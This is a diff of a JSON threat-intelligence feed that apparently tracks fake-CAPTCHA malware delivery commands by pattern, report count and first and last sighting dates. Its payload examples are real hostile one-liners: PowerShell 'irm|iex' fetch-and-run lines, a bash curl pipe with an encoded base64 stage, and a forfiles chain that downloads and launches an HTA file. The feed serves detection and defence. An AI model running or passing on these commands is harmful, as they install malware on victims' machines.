@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 20,
-    "ReportCount": 20,
-    "FirstSeen": "2026-12-01T14:37:03.335000+00:00",
+    "DistinctPayloadCount": 19,
+    "ReportCount": 19,
+    "FirstSeen": "2026-12-02T05:24:40.356000+00:00",
     "LastSeen": "2026-12-08T11:53:39.067000+00:00",
     "ReportIds": [
-      "cmx4sw78x019d0omlc5gfwn1x",
       "cmx5olom209ym0oml58cxaomx",
       "cmx5vuu4s0a6b0omlxnwfx5v0",
       "cmx5vvesc0a720omlmz5ioatn",
@@ -46,8 +45,7 @@
       "irm 'cloflare-codes.beer/5024b3d8be0f2098'|iex;",
       "irm 'cloflare-codes.beer/52fc2a4064b2f034'|iex;",
       "irm 'cloflare-codes.beer/703c1d858e4332b1'|iex;",
-      "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;",
-      "irm 'codes-veri.beer/9d9852bdb5585567'|iex;"
+      "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;"
     ]
   },
   {
@@ -159,9 +157,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 4,
-    "ReportCount": 201,
+    "ReportCount": 202,
     "FirstSeen": "2026-12-01T16:57:30.819000+00:00",
-    "LastSeen": "2026-12-08T13:35:10.779000+00:00",
+    "LastSeen": "2026-12-08T14:59:48.984000+00:00",
     "ReportIds": [
       "cmx4xwtx101rt0omlt2kxoc9j",
       "cmx528h9p01sz0omlbgs16gna",
@@ -363,7 +361,8 @@
       "cmxdzk99h03gf0oml0sy681c3",
       "cmxe6ndtv04ev0omlrutd1cmv",
       "cmxe746it04g90omlsqynl8fw",
-      "cmxeqrlac069o0omls1r8x78e"
+      "cmxeqrlac069o0omls1r8x78e",
+      "cmxetsfn206d50oml2zvtvasc"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/c51-4347-a849-277d05af17c/-/raw/main/42d3-a28c-7c2cd855807e | IEX",
@@ -550,19 +549,6 @@
     ],
     "PayloadExamples": [
       "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix[.]artoftheseas[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
-    ]
-  },
-  {
-    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z.artiglobe.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-01T14:31:35.240000+00:00",
-    "LastSeen": "2026-12-01T14:31:35.240000+00:00",
-    "ReportIds": [
-      "cmx4sp62c012g0omlcgmc9h9w"
-    ],
-    "PayloadExamples": [
-      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z[.]artiglobe[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
@@ -758,6 +744,19 @@
     ],
     "PayloadExamples": [
       "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS 'https://t-trustresnew[.]com/x/wp' >/dev/null"
+    ]
+  },
+  {
+    "Pattern": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-08T14:59:34.958000+00:00",
+    "LastSeen": "2026-12-08T14:59:34.958000+00:00",
+    "ReportIds": [
+      "cmxets4tj06cm0oml21ruuleo"
+    ],
+    "PayloadExamples": [
+      "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
     ]
   },
   {
